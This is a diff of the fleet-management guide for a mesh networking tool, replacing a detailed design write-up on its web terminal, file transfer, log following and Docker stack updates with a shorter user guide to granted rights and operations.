-| changes the cursor between modes | `DECSCUSR` (`CSI n SP q`): a block, an underline or a bar |
-| asks what colour the background is | an `OSC 11` answer, so an editor picks the right scheme. `OSC 52` (a remote program writing this machine's clipboard) is swallowed, never obeyed |
-| draws with the old line-drawing set | `ESC ( 0`, mapped to the Unicode box characters |
-
-Two of those are why a pane that resizes has to say so. A pty carries
-`TIOCSWINSZ`; the kernel raises `SIGWINCH` on the program when it changes. So
-the pane is measured, the size goes to the pty, the emulator's own grid is
-resized **keeping what is on it** — a shell at a prompt is never told anything
-and never repaints — and the program redraws itself. The pane is watched with a
-`ResizeObserver` rather than the window: a tab switching, a key row appearing or
-a font loading all change the pane while the window stands still.
-
-### Why the screen is a canvas
-
-A grid of text laid out in the DOM depends on **every glyph having the same
-advance**. `btop` draws with box-drawing and braille characters, which many
-monospace fonts do not carry; the browser then falls back per glyph, the advance
-changes mid-line, and every column after it drifts. That is what a broken `btop`
-looks like, and no font stack fixes it — the fallback is per character and the
-fonts that have those glyphs are not the ones a console picks for a code
-snippet.
-
-So each cell is **drawn at `col * cw`** on a canvas, and `fillText`'s own
-`maxWidth` condenses a glyph that came from a wider fallback into the cell it
-belongs to. Alignment stops being a property of the font. There is a stack of
-its own (`--term-font`) that prefers families which *do* carry those glyphs,
-because a condensed glyph still looks worse than a right one — but nothing
-depends on it.
-
-It is also what a repaint costs. The DOM version rebuilt a few thousand nodes
-for a frame in which a program moved one line; here the emulator marks the rows
-it touched, a repaint draws those rows, and a row is a handful of canvas calls.
-Repaints are coalesced on `requestAnimationFrame`, so a screen that arrives in
-three chunks is painted once, in step with the display.
-
-Two things follow from drawing rather than laying out, and both are handled
-rather than lost: **selection** is the screen's own (drag to select, `Copy` and
-Ctrl-C take it), and the **scrollback** is reached with the wheel or
-Shift-PageUp/PageDown, with a "back to the bottom" chip while you are above it.
-A screen reader gets the same text from an off-screen mirror written as
-`textContent` — which is also why escaping stopped being load-bearing here:
-nothing on this path builds markup any more.
-
-> **Output is read, not polled.** A timer is a floor on latency — half the
-> interval on average — and it is paid on every keystroke, because what a person
-> sees after typing is the echo coming back. `GET /api/fleet/shell?…&wait=1` is
-> **held** until the pty produces bytes, and the page asks again as soon as it is
-> answered. An idle shell costs one parked request; a keystroke costs one round
-> trip. The hold is bounded in time and in how many can be parked at once, since
-> each one is a thread of the console's server.
-
-> **And it is sent in order.** The agent used to spawn a task per 4 kB read from
-> the pty; two sends in flight arrive in whichever order they finish, and a
-> terminal stream out of order is not slow output, it is garbage. One task per
-> shell drains the buffer instead — which also coalesces the burst a redraw
-> arrives in into one frame. The buffer is bounded; when a program outruns the
-> link the **oldest** bytes go, because the tail is what a screen shows.
-
-The rest of that path was measured rather than assumed, and three things on it
-were costing more than the network:
-
-| Where | What it was | What it is |
+| Right | Name on the wire | What it allows |
 |---|---|---|
-| the emulator's parser | `data.slice(i)` at every escape, to run a regex against — **quadratic** in the size of a frame, and a frame from a full-screen program is thousands of escapes | sticky regexes, matched at the escape's own offset |
-| the console's held read | `bytes(record["data"])` copied the whole quarter-megabyte buffer to hand back the last few hundred bytes, many times a second | the buffer is sliced |
-| the pty reader | 4 kB a read, so one screenful was a dozen wake-ups and a dozen frames on the mesh | 64 kB a read, 32 kB a frame |
+| State | `status` | uptime, load, memory, disks |
+| Logs | `logs` | reading and following that node's log |
+| Links | `links` | reading which nodes it is connected to |
+| Invite | `invite` | asking it for an invitation to its network, good for one machine — where that node may itself invite |
+| System update | `update` | running the machine's package manager upgrade |
+| Network search | `scan` | looking for SSH machines on its local network |
+| Install on others | `provision` | installing NMesh on machines it can reach. **Full control in effect** |
+| Terminal | `shell` | a shell as the node's account, **and its files**. **Full control in effect** |
+| Docker | `docker` | containers, images, stacks, Portainer. **Equivalent to root** |
+| Console | `manage` | that node's web console; **its console password is still required** |
+| Trust | `govern` | what that node trusts: signing keys, installed versions, invitations, network membership, roots, permissions of its apps, where its console listens. Needs Console. **Full control in effect** |
+| Console without password | `passwordless` | opening that console on the grant alone. Needs Console |
+| Apps | `apps` | that node's apps from its console, **its conversations included**. Needs Console |
+| — | `full` | everything above, what a console never lets travel, and the nodes that one manages |
 
-### The terminal, full screen and on a phone
+One right never implies another, `full` excepted. In particular Console does not
+give Invite, Trust or the apps.
 
-The panel on `/fleet` is a terminal in a box: two thirds of the viewport, a rail
-beside it, and on a phone a keyboard over what is left. **Full screen** opens
-the same session at `/term`, in a **tab** — never a pop-up window, because a
-700px window is the box being escaped. `/term?node=<id>` goes straight to one
-machine; a session this console already holds is picked back up rather than a
-second one being started.
+### Changing or ending it
 
-Both draw the same terminal: one emulator, one session driver
-([`src/webassets/terminal.py`](../../src/webassets/terminal.py)), mounted by
-both pages. Two terminals would be two copies of every bug in one.
+A machine's card has two lines, one for each direction: **What you can do
+there** and **What it can do here**, each with **Change**.
 
-Nothing about a terminal on Android is automatic, and each of these is a
-deliberate answer to that:
+- **Giving a right up** is immediate and asks nobody.
+- **Asking for more** sends a new request, which a person on that machine answers
+  as the first time.
+- **What another node can do here** is changed under **Who can act on this
+  machine → Change what it can do**, then **Apply**. It takes effect at once.
+- **Cut off** ends both directions and closes what was open. If the other machine
+  is out of reach, it is cut off here all the same, and told when it comes back
+  (for up to 30 days).
 
-| What a phone does | What the page does about it |
+`nmeshctl fleet grant <id> …` and `nmeshctl fleet revoke <id>` do the same from a
+terminal; see [`../CLI/guide`](../CLI/guide).
+
+## A machine's card
+
+The large button does what is most useful with the rights you hold: **Update**,
+else open a terminal, else check it now. The rest is under the fold: its state,
+**Check now**, **Open a terminal**, **Docker**, **Logs**, **Invite**, **Search
+its network**, **Groups** and **Details** — the same sheet as in the console.
+
+When a machine does not answer, its card says so and offers **Retry**. **No
+answer does not mean it did not happen**: an answer that arrives in the next ten
+minutes still corrects the card.
+
+What a card shows is that machine's own word. It cannot reach another card, but
+it can be false.
+
+**Groups** are names you give to several machines, to update them together. They
+stay on this console: the machines are not told, and a group gives nobody a
+right. **Update the group** runs *Update* on each, and says which were skipped.
+
+## Updating a machine
+
+**Update** runs that machine's package manager (and, if you chose some, brings
+its Docker stacks up to date). Each step shows as it starts, then its output,
+then the result.
+
+It needs root there with nobody in front, so the right is kept as narrow as
+possible: `install.sh` writes a sudo rule for **one fixed script that takes no
+argument**, outside the folder the node can write. Nothing a node sends can
+choose a package or a flag. `./install.sh --no-allow-update` takes it away.
+Homebrew runs as the node's own account and needs no rule.
+
+Updating NMesh itself is another matter: [`../Updates/guide`](../Updates/guide).
+
+## Terminal
+
+**Open** starts a shell on the machine picked, as the account its node runs
+under. It is a real terminal: full-screen programs, colours, the mouse and
+password prompts work. There is no root right to grant: type `sudo` and the
+password.
+
+- **Full screen** opens the same session in a tab (`/term`), which also suits a
+  phone: a row of keys has Esc, Tab, Ctrl, Alt and the arrows, and Ctrl and Alt
+  stay armed for the next key.
+- The chip *Connected to …* names the machine. Choosing another asks first, then
+  closes the shell.
+- Ctrl-C copies while something is selected and interrupts otherwise. Ctrl-V
+  pastes; several lines are shown first when the program would run them one by
+  one. A paste is at most 256 KiB: send a file beyond that.
+- When a session ends or the link drops, the screen says so and **Open a new
+  one** (or Enter) starts again.
+- A machine hosts four shells at once. One that is silent and that nobody watches
+  ends after 15 minutes; one that keeps printing with nobody watching, after 4
+  hours.
+
+> Opening a shell is signed; the keystrokes after it are not signed one by one.
+> They travel in the same encrypted session, bound to that shell and that node.
+
+### Files
+
+**Files**, on the terminal page, lists folders and can download, upload and make
+a folder. It comes with the Terminal right, since a shell already gives it.
+
+Regular files only, 32 MiB each way, 500 rows per listing (the rest is counted).
+An upload replaces a file only after you said yes, and only once it has fully
+arrived. A replaced file keeps its permissions, without setuid or setgid.
+
+## Docker
+
+One machine at a time, for those that granted Docker. What is shown is read from
+the machine itself.
+
+- **Stacks** — a card for each compose project: who owns it (Portainer or
+  compose), its services, and what **Update** will do. **Check for updates** asks
+  the registries and downloads no image. **Deploy a stack** writes a compose file
+  there and starts it; a name already in use is refused unless you ask to replace
+  it. The switch *Also update it with the "Update" button of the machine* adds the
+  stack to the machine's own update.
+- **Containers**, **Images**, **Volumes & networks** — start, stop, remove, logs,
+  **Run a container**, **Download** an image. Each port you open says who will be
+  able to reach it.
+- **Portainer** — optional, for stacks Portainer owns. **Read its certificate**,
+  compare the fingerprint, accept only that one, then give a token. The token is
+  checked, kept encrypted on that machine and never read back. Plain HTTP is
+  accepted only to the machine itself.
+
+How a stack is updated depends on its owner: through Portainer when it owns the
+stack and is connected; with `docker compose pull` and `up -d` when the file can
+be read there; otherwise container by container. In that last case the old
+container is kept aside until the new one has stayed up for five seconds, and put
+back if it does not. Volumes are kept.
+
+**A node never stops or replaces its own container**: those buttons are not
+offered, and the machine refuses them. Update it from the machine, with
+`docker compose pull && docker compose up -d`.
+
+## Logs
+
+**Logs** shows the lines collected from the machines you manage, filtered by
+machine, level, source, text and time. It reads the copy kept here, in memory;
+**Ask this machine now** is the button that goes and asks.
+
+**Two permissions are needed on the machine being read**: the Logs right granted
+to you, *and* the permission to read the log given to its own Fleet app on its
+**Apps** page. Without the second, the panel says "It sends nothing" with the
+reason. The Links right works the same way, for the console's mesh map.
+
+**What is collected** sets the rule for every machine: all the time, only while
+its log is on screen (the default), or nothing until asked. A machine's card can
+have its own rule. 2 MB are kept for each machine unless you change it, 64 at
+most.
+
+## Driving another machine's console
+
+With the Console right, that machine appears in the console's machine selector.
+Pick it, type **its** console password, and the console shows that machine. The
+top of the page changes colour while you are there.
+
+Two keys, held by two people: the grant given on that machine, and its password.
+Neither opens anything alone, **unless Console without password was granted**. The
+password travels inside the encrypted session and is not stored. Signing out here
+closes the sessions opened from here.
+
+The far machine decides what it answers, and refuses the rest:
+
+| Needs | For |
 |---|---|
-| the keyboard only appears for a focused editable element | there is a real one behind the screen; a tap on the terminal focuses it |
-| an IME reports `keydown` as `229`, with no usable key | what was typed is read from `input` events instead, and the field is emptied again at once |
-| backspace on an empty field fires no `input` at all | it is caught in `beforeinput` (`deleteContentBackward`) |
-| Enter inserts a line break | it is translated to a carriage return, which is what a pty expects |
-| there is no Esc, Tab, Ctrl, Alt or arrow key | a row of them under the screen — the arrangement Termux settled on, for the same reasons |
-| two keys at once is not something a touch screen does | **Ctrl and Alt are sticky**: armed, they apply to the next key and release |
-| the soft keyboard shrinks the *visual* viewport rather than scrolling | the layout follows `visualViewport`, so the key row stays above the keyboard |
-| a button press steals focus and folds the keyboard away | the key row cancels the default on `pointerdown`, so focus never leaves |
-| the pane changes size when the keyboard opens | the element is watched, the pty is told, and the grid is resized keeping its content |
+| `manage` | its settings, transports, links, trace, password |
+| and `govern` | what it trusts |
+| and `apps` | its apps, conversations and address books |
+| `full` | its Fleet page, the machines it manages, and what otherwise never travels |
 
-**Copy and paste both work.** *Copy* takes the selection, or the whole screen
-as characters when there is none. *Paste* is announced as a paste when the
-program asked to be told (`?2004`), which is what stops an editor
-auto-indenting every line of it. *Paste* asks the browser for the clipboard and sends it; when
-the browser refuses to hand it over silently — Firefox, and most of Android — a
-field to paste into is offered instead, which is the one path that always works.
-A `paste` event on the terminal or the hidden field goes straight through, and
-Ctrl-C / Ctrl-V with a selection are left to the browser.
+## Installing on a new machine
 
-> **Keystrokes are queued, never fired in parallel.** One request per key looks
-> fine and is not: two POSTs in flight reach a threaded server in whichever order
-> they finish, so typing quickly delivered `panle` instead of `panel`. The driver
-> drains a buffer instead, which keeps the order and coalesces a burst into one
-> request.
+**Install on a new machine** installs NMesh over SSH. The machine doing the SSH is
+this one, or a machine you manage that granted Network search and Install on
+others. It needs an OpenSSH client.
 
-### Files: the same right, a different door
+### 1. Find the machines
 
-`shell` also opens the machine's files — **Files** in the terminal page's top
-bar. It grants nothing new: an operator who can open a shell as that user can
-already `ls`, `cat` and `tee` anything that user can reach. What it adds is the
-case a terminal is bad at, and a phone worse: getting a file off the machine, or
-onto it, without typing `scp`.
+**Search from** picks which machine looks; **Where** says at what:
 
-The window names the machine it is on, always the one the terminal's picker names;
-moving to another machine drops the path and the listing, and a listing that
-arrives late is not drawn. An upload that would replace a file asks first, with the
-file, the folder and the machine named. The folder is read again just before
-asking, and a listing that was cut short asks too, because it cannot say a name is
-free.
-
-**The node refuses too.** A write says `overwrite`; without it, an existing file is
-refused before any byte is sent and again, atomically, when the upload lands, so a
-file that appears in between is safe. The console sends `overwrite: false` unless
-the page says the person agreed. A frame with no such field comes from an older
-console and replaces, as it always did; towards an older node, which ignores the
-field, this console lists the folder first. The refusal carries the code
-`file_exists`, and the page then asks about that one file and sends it again with
-`overwrite` on a yes.
-
-Four operations, and deliberately only four for now: **list**, **download**,
-**upload**, **new folder**.
-
-| | |
+| Where | Effect |
 |---|---|
-| where it starts | the node's own home, when nobody said otherwise |
-| what a path may be | absolute, bounded, NUL-free, resolved before use. A relative path is refused: it would resolve against a working directory the operator cannot see, which is a different file on every node |
-| what may be transferred | **regular files only**. Reading `/dev/zero` never ends and a fifo blocks whoever opens it — neither is a file transfer |
-| a listing | capped at `MAX_ENTRIES` (500) and says how many it left out; directories first, then names, decided in the node so every front end agrees. A directory with more than `MAX_SCAN` (10,000) names is *counted* rather than read: sorting cannot start until every name is in memory |
-| a download | pulled in `READ_SLICE` (32 KiB) slices at explicit offsets, so a slice that goes missing is re-asked for rather than a transfer restarted |
-| an upload | pushed in `WRITE_SLICE` (24 KiB) slices into a **temporary file beside its target**, renamed into place only when it is whole — an interrupted transfer never half-replaces the file it was meant to update. A replaced file keeps its permissions (without setuid, setgid or sticky), so an upload never widens who can read it; a new one is `0644`. Out-of-order slices end it |
-| the ceiling | `MAX_TRANSFER`, 32 MiB either way. This is a file manager, not a way to stream a disk image through a web page |
-| a disk that does not answer | every operation runs in a thread (`fleet_host.FILES`, a `HostWorker`: 8 at once, 20 s each), never on the loop the links and the console run on. A thread stuck in the kernel cannot be stopped, so it keeps its place until it returns; when all 8 are held that way, requests are refused at once. An operation given up on may still finish on the disk, except an upload, which is dropped |
-| an abandoned upload | reaped after `UPLOAD_IDLE` (5 min), and dropped at once if the `shell` right is taken back |
-
-The name a download arrives under is cleaned before it goes into a
-`Content-Disposition` header: it comes off a machine somebody else runs, and a
-quote or a newline in it would end the header and start writing another.
-
-### Status, and the disks it lists
-
-A status is read in threads too, in two halves of `STATUS_TIMEOUT` (5 s): the
-machine, then its disks. When the disks do not answer, the report goes out with an
-empty `disks` and everything else.
-
-Network filesystems are not listed at all (NFS, CIFS/SMB, 9p, Ceph, GlusterFS and
-the others in `fleet_host._NETWORK_FS`, and every `fuse.*` such as sshfs), nor is
-anything mounted beneath one: asking a server that went away how full it is never
-returns. `fuseblk` is a local disk and stays.
-
-### An update's progress
-
-An update takes minutes. Every step is announced **before** it runs (progress
-that appears only once a step is finished is a summary, not progress):
-`step 1/2: apt-get update`, then the real output, then the result with the
-elapsed time. The node list shows a bar and the current step, and keeps the last
-outcome once it is done.
-
-### A machine that says nonsense
-
-A machine's status is its own word, and it is drawn on a card that also carries
-the button to get rid of it. So a status that cannot be read is said to be
-unreadable in its place, a card that cannot be drawn at all is replaced by one
-with its name, its id and **Revoke**, and each part of the page is painted on its
-own: one machine costs at most its own card (`statusPart`, `eachCard`).
-
-## How a node is named here
-
-A managed node's card shows, in order of preference: the **label** this operator
-gave it, then the node's own **pseudo** (its signed name, see
-[`Docs/Pseudos/guide`](../Pseudos/guide)), then its id — and the id is on the
-card regardless, because a name is never what you check before acting on a
-machine. The pseudos are kept fresh by a small poll (`_NAMES_REFRESH`) against
-the node's book of claims; a node the fleet has never met simply has no name.
-
-The label and the pseudo are different things on purpose: the label is *yours*,
-private to this fleet, and says what a machine is to you; the pseudo is the
-node's own, signed by it, and says what it calls itself.
-
-## Seeing a node as the console sees it
-
-Every card — a managed node, or a node that manages this one — carries a
-**Details** button opening the shared node card in fleet's sheet: the real link,
-its addresses, the latency, and what each side is allowed to do to the other. It
-is the same view as in the console and in chat
-(`src/webassets/nodeview.py`), mounted here rather than copied.
-
-The "Message" button is there; the fleet buttons are not, since you are already
-inside fleet.
-
-That card is also where a machine's **log collection** is decided, wherever the
-card is opened from — the console's map, chat, fleet, or `/node`. It reads the
-`logs` block of `fleet.relation` (what the policy is, whether we are following
-it now, how many lines are held here) and the one control changes it
-(`fleet.logs_policy`). The decision is about a machine, so it belongs on that
-machine's card rather than only in a settings panel; the same policy also shows
-on its node card in the Nodes tab and in Fleet → Logs.
-
-`relation` travels to another operator's console, as it always did — it is a
-read of this node's ledger. `logs_policy` does **not**: what this console
-collects is a decision about this operator's own machine, like `enrol`.
-
-## The logs of the machines it manages (Fleet → Logs)
-
-A machine's own log answers "what is happening there, now". What a fleet wants
-is "what happened on any of them while nobody was looking", which a ring on a
-machine that has since rebooted cannot answer — so the operator's node keeps a
-copy: one bounded ring per machine (`src/apps/fleet_logs.py`), filled by
-**following** the machine, and read by the Logs panel without ever asking the
-network.
-
-**Two grants, on the machine being read.** Its human grants this operator the
-`logs` capability (the ledger), *and* gives its own fleet app the `logs` read
-grant in its Apps page — the fleet app reads the machine's log through the data
-connector like any app, and is not trusted with the machine's diary because of
-its name. A machine missing the second answers every follow with a refusal; the
-panel says so **once, on that machine's line** ("It sends nothing: …"), rather than as an error in the activity feed every time the follow is
-renewed.
-
-**Following keeps the machine's log on.** Nothing is kept there by default, and
-a follow used to receive nothing at all on a machine where nobody had pressed
-*Start*: the fleet app's subscription is now a hold on that ring
-([`../Architecture/logging.md`](../Architecture/logging.md#who-keeps-it-on)),
-taken while anybody follows and let go — with what was kept — when the last
-follower goes. The machine's own console shows that it is being kept "for a
-console or app following it".
-
-**Which machines are followed** is a policy per machine with a fleet-wide
-default: `always`, `active` (only while a page is open on it — the default), or
-`never` (asked only when somebody presses *Ask this machine now*). It is chosen on
-the machine's card, which reads the policies when the page opens rather than when
-the Logs panel does; the default is under **What is collected**. Follows are
-reconciled and renewed every minute (`_FOLLOW_INTERVAL`) and expire on the
-machine unless renewed (`LOG_FOLLOW_TTL`), so a console that died stops costing
-anything without the machine having to notice.
-
-**A restart is not the end of the log.** A machine numbers its lines again from
-one every time it restarts, which is every update. Every answer and every push
-names the **run** its numbers belong to, and a follow carries the number *and*
-the run this node holds: a machine that restarted answers from the start of its
-new run, and the copy here starts its count over with a line saying so. Before,
-the copy dropped every line numbered at or below the highest it had seen, and a
-follow asked "since 5000" of a ring at 3 — after the first restart of a managed
-machine, nothing it said was ever collected again.
-
-**The panel** reads `GET /api/fleet/logs` every two seconds while it is open and
-the tab is on screen — what this node holds, merged across machines, newest
-first by **this** node's clock (a machine supplies its own `said_at`, shown but
-never sorted on: a machine we manage is an adversary that happens to hold a
-grant). It used to assign the request's envelope (`{ok, status, data}`) as the
-answer, so it showed "Nothing collected yet" over thousands of held lines and the
-per-machine policy lines on the cards never knew a policy.
-
-| Bound | Value |
-|---|---|
-| `MAX_LOG_FOLLOWERS` | 16 consoles following one machine |
-| `LOG_FOLLOW_TTL` | 300 s, renewed every 60 s |
-| `LOG_LINES_PER_PUSH` / `MAX_LOG_LINES` | 64 lines per push / 500 per answer |
-| `fleet_logs.DEFAULT_MEGABYTES` / `MAX_MEGABYTES` | 2 / 64 MB per machine here |
-| `fleet_logs.MAX_NODES` | 128 machines' rings at once; the quietest goes first |
-
-## The map, past what one node can see
-
-The console's mesh map draws what its node can *measure*: its own links, and the
-sessions it routes through them. The layer past that is what the machines
-themselves say — and fleet is what asks, holds and refreshes it
-([`Docs/WebConsole/guide`](../WebConsole/guide)).
-
-### It is a subscription, not a poll
-
-`LINKS_REQUEST` with `op: "follow"` registers the asking console for
-`LINK_FOLLOW_TTL` (40 s). The machine then pushes its link list **when the list
-changes**, and again on a slow beat (`LINKS_EVERY`, 10 s) so that "still true"
-is something the map is *told* rather than something it assumes.
-
-What counts as a change is the identities and the media, never the latencies: a
-round-trip time moves on every probe, and pushing for that would cost a frame
-per follower per second and say nothing.
-
-Two grants, as with the log, and a refusal says which one is missing: the
-operator needs `links` in the ledger, and the machine's own fleet app needs the
-node's `readstate.links` permission (the `links` grant, Apps page) to read it at all — an app is not trusted with
-the machine's neighbours because it happens to be fleet.
-
-### What the operator keeps is a freshness book, not a history
-
-`src/apps/fleet_links.py` holds one entry per machine, **in memory**, and drops
-anything not confirmed within `FRESH_FOR` (45 s). A map showing a link that died
-twenty minutes ago is worse than one missing it: one is incomplete, the other is
-wrong, and only one of them looks right.
-
-A machine's answer **replaces** what it said before — a link it no longer names
-is a link that ended — and two machines reporting the same link draw one edge.
-Bounded at `MAX_SOURCES` machines, `MAX_LINKS_PER_SOURCE` links from any one
-answer, `MAX_EDGES` in total. Every field is bounded on arrival: a machine we
-manage is an adversary that happens to hold a grant.
-
-It lives in fleet rather than in the page so that a reload does not empty the
-map and two tabs do not each go asking every machine — and in memory only,
-because a claim about somebody else's neighbours is not something to still have
-after a restart.
-
-### Nothing is followed while nobody is looking
-
-Asking for the map (`map_links`) is what tells this node somebody is drawing it.
-That mark decays on its own — a page that was closed stops saying it, and a
-browser that died says nothing at all — and the reconciliation loop then takes
-the follows back and drops what was held. A map nobody has open costs nothing:
-no frames, no state, nothing kept.
-
-| Operation | Answers |
-|---|---|
-| `map_links` | the edges being reported right now, each with who said it and how old their word is; also what is being followed and which machines may be asked |
-| `map_targets` | machines that granted `manage`, and whether each opens without a password. Not whether a session is open: that belongs to a sign-in, which an app call does not carry (`GET /api/remote/targets` says it) |
-| `map_overlay` | what fleet knows about each node — managed, controls this node, log being collected — in fleet's words |
-
-None of the three travels. That is the harder half of the decision and it is
-deliberate: none of them *acts*, so letting them ride to another operator's
-console looks harmless — but together they hand that operator the list of
-machines this node manages and can reach, which is precisely how a node somebody
-manages becomes a way to reach the nodes *it* manages. `relation` may travel
-because it answers about one node the caller already named; these answer about
-all of them.
-
-## Docker: stacks, and bringing them up to date (Fleet → Docker)
-
-The `docker` right, on one machine at a time. Everything is read from what the
-machine runs — there is no database of stacks anywhere, ours or anybody's — and
-the code is split along that line: `fleet_docker.py` speaks the Engine API over
-the machine's socket, `fleet_stacks.py` turns its containers into stacks and
-updates them, `fleet_portainer.py` speaks Portainer's API.
-
-### Finding the stacks, and who owns each one
-
-A **stack** is a compose project. Compose labels every container it creates with
-its project, its service, the files it read and the directory it read them from,
-so one `GET /containers/json` is enough to rebuild the list. Each stack then has
-an **owner**:
-
-| Owner | Recognised by | Its file lives |
-|---|---|---|
-| **portainer** | its directory is `/data/compose/<id>` | in Portainer's volume and database |
-| **compose** | anything else | on the machine, where the label says |
-
-Portainer **labels nothing of its own** on a stack's containers (measured on
-Portainer CE 2.45): it runs compose with its stack directory, which is a path
-inside its own container. That path is what gives it away, and the number in it
-is Portainer's stack id — used to match the stack to Portainer's record exactly
-rather than by a name that another environment may reuse.
-
-A **Portainer server** on the machine is found from its container
-(`io.portainer.server=true`, or the `portainer/portainer[-ce|-ee]` image), with
-the address it publishes as seen from the machine itself (`https://127.0.0.1:9443`
-for a wildcard bind). A `portainer/agent` container is noted too: that machine's
-stacks are deployed by a Portainer elsewhere. None of this needs a credential.
-
-`docker compose` is *asked* (`docker compose version`, then the old
-`docker-compose`), never assumed from a `docker` binary on the PATH — the CLI is
-very often installed without the plugin. The answer is believed for ten minutes.
-
-### How *Update* brings a stack up to date
-
-Each stack says, before anything is done, which of three acts its Update is and
-why (`method`, `why` in the `stacks` answer):
-
-1. **Portainer** — owner Portainer, and a Portainer connected on that node. Its
-   API does what its own *Pull and redeploy* does: a git stack is redeployed
-   from its reference, a file stack with the file Portainer holds, both with
-   `PullImage`. The stack's **environment is read and handed straight back**:
-   Portainer *replaces* a stack's environment with what a redeploy carries, so
-   an empty list there erases it (BUGSVULNS 117). A git stack whose credentials
-   Portainer stored is asked to use them (authentication on, empty password);
-   saying "no authentication" makes Portainer forget them. Recent Portainer
-   answers a redeploy while it is still deploying (status 3) and recreates the
-   containers afterwards, so the update is done only once Portainer says so
-   (polled every `SETTLE_POLL`, 2 s); a failed deployment is reported with
-   Portainer's own message.
-2. **Compose** — owner compose, its files readable by the node's account, and
-   compose installed: `compose pull` (`--ignore-buildable` from 2.15), then
-   `compose up -d`, with `--project-name`, `--project-directory` and every `-f`
-   the labels recorded. **No `--remove-orphans`**: a service dropped from the
-   file is somebody's decision about their data, not a side effect of an update.
-3. **Engine** — everything else: a Portainer stack with no Portainer connected,
-   a file the node cannot read, no compose. Each image the stack's containers
-   were created from is pulled **once**, and each container whose image moved is
-   recreated (below). A service that cannot be updated costs only itself; the
-   update as a whole then fails, naming each one and why.
-
-A Portainer stack is **never** updated by re-running compose on a copy of
-Portainer's directory, though that directory can be read through the Engine: a
-relative bind (`./data`, which Portainer resolves to `/data/compose/<id>/data` on
-the *host*) and an `env_file: stack.env` resolve against a different directory,
-and the containers come back configured differently — the compose hash of such a
-service changes, measured. The Engine way keeps exactly what runs.
-
-### Recreating a container through the Engine
-
-`fleet_stacks.recreate`: the container's own configuration (`GET
-/containers/<id>/json`), less what the **old image** supplied, becomes the body of
-its replacement — so the new image's environment, command, labels, ports and
-volumes apply as they would to a container created fresh, and what the container
-was *given* is kept. In detail:
-
-- environment entries, labels, exposed ports and volumes equal to the old
-  image's are dropped; `Entrypoint` likewise, and `Cmd` only when the entrypoint
-  is the image's too (`--entrypoint` clears the image's command, so a command
-  beside a custom entrypoint was given);
-- the hostname is dropped when it is the old container's id (the daemon's
-  default), kept when somebody chose it;
-- **anonymous volumes are carried over by name** — as a bind for one the image
-  declared, as the missing `Source` of one compose declared in `HostConfig.Mounts`
-  — or the replacement would start with an empty one;
-- network aliases are kept without the old short id; static addresses
-  (`IPAMConfig`) are kept; the primary network is attached at create time and the
-  others joined after (an Engine before API 1.44 attaches one at create);
-- `com.docker.compose.image` is set to the new image id, so compose does not read
-  the container as diverged and recreate it again.
-
-The sequence is stop, rename the old one aside, create, join networks, start, and
-check the new one is **still running after `SETTLE` (5 s)**. If anything fails, or
-the new one stopped, it is deleted and the old one renamed back and restarted:
-a bad image costs seconds of downtime, not the service. Only then is the old one
-deleted — without `v=1`, so its volumes stay. A container named by digest, or by
-image id, is `pinned` and left alone; one that another container shares a network
-with (`network_mode: container:…`) is refused, because recreating it alone would
-strand its partner.
-
-**Being interrupted puts it back too.** An update cancelled half way (the app
-turned off, the node stopping) does what a failed one does. A node killed outright
-cannot, so `fleet_stacks.recover()`, called once when the app starts, looks for
-containers named `<name>-nmesh-old-<id>` — the id being the container's own is what
-proves the name was given here — whose replacement does not exist, or was created
-and never started, and puts them back. A `-stopped` at the end marks one that was
-not running: it gets its name back and is not started. Where the replacement ran,
-the old one is only left over and is not touched.
-
-If the old container cannot be deleted once the new one runs, the update has
-succeeded all the same; the answer names what is left in `leftover`.
-
-**A node never does this to itself.** A node running in a container that can reach
-the daemon would stop its own program before the replacement exists, and
-`restart: unless-stopped` does not bring back what was stopped on purpose. Its own
-container is recognised (`fleet_docker.is_own`) from the files the runtime mounts
-into it (`/proc/self/mountinfo`), its cgroup, or, when neither names it, its
-hostname against each container's description. These are refused, with the code
-`own_container`:
-
-- on that container: stop, restart, kill, pause, remove, recreate;
-- on its compose project: everything but *start*, updating it, and deploying
-  another file under its name;
-- through Portainer: stop, and so restart, which is a stop and a start.
-
-Rows about it carry `own`, and the page then offers none of these and says why.
-
-Update it from the machine: `docker compose pull && docker compose up -d`. One way
-is safe from here and stays: the **update** of a stack a connected Portainer owns,
-since Portainer does the work and survives it. A container's row and a stack's row
-carry `own: true` for it, so that a page offers nothing that would be refused.
-
-### Checking for updates
-
-`check` asks, for each image reference the machine's containers use (at most
-`MAX_CHECKS`, six at a time), what the registry serves under it now — through the
-daemon's `GET /distribution/<ref>/json`, which reads a manifest and downloads
-nothing — and compares it with the image's `RepoDigests`. Each container is then
-`current`, `outdated`, `pulled` (a newer image is already here and the container
-still runs the old one), `pinned`, `local` (never came from a registry) or
-`unknown` (the registry would not say, with its reason). A container listed by
-image id is looked up by the name it was created from: that is exactly the one
-whose tag has moved on.
-
-A private registry is reached with the node account's own `docker login`
-(`~/.docker/config.json`, `auths`), sent to the local daemon as `X-Registry-Auth`
-and nowhere else. Credentials kept by a credential helper are not in that file,
-so such a registry is asked anonymously and says so in its refusal.
-
-### Connecting a Portainer
-
-Optional, per node, and only useful for stacks Portainer owns. The panel offers
-the address the Portainer container publishes; **Read its certificate** (`op:
-portainer_probe`) connects without a token, reads the version Portainer reports
-at `/api/system/status` and the SHA-256 of the certificate it presents, and the
-operator pins that fingerprint — the self-signed certificate of a Portainer on a
-private network is accepted only as an anchor somebody chose. Plain HTTP is
-accepted only to the machine's own loopback. The token is then proved (an
-`/api/endpoints` call) before it is stored in the encrypted drawer, and is never
-read back over the mesh: what comes back is `{connected, url, pinned}`.
-
-A stopped Portainer stack has no container to be found by; with Portainer
-connected, those of **this machine's** environment are listed too (Portainer
-manages other machines through their agents, and their stacks are theirs).
-
-### Start, stop, restart, the file, a new stack
-
-Start, stop and restart follow the same owner: Portainer's API (which has no
-restart, so a stop and a start), else compose with the file, else container by
-container with dependencies (`com.docker.compose.depends_on`) started first and
-stopped last. *Down* needs the compose file and is refused for a Portainer stack.
-
-**Compose file** shows the compose file a stack came from: Portainer's through its API, or
-read out of the Portainer container through the Engine's archive route when none
-is connected (the volume's files are root's on the host; the node's account is
-not), or the file on disk. Only the compose file: the `stack.env` beside it holds
-the stack's variables, and values do not travel — names do. The path on disk comes
-from a label, which whoever created the container wrote, so the file has to be a
-compose file: `.yml` or `.yaml`, a regular file, still in the directory it is named
-in once links are followed, and with a `services` (or `include`) section. Anything
-else is `compose_file_unreadable`.
-
-**Deploy a stack** writes the file under the node's own state
-(`<state>/stacks/<name>/docker-compose.yml`, mode 600) and runs `compose up -d`;
-or, with Portainer connected, hands it to Portainer on this machine's environment,
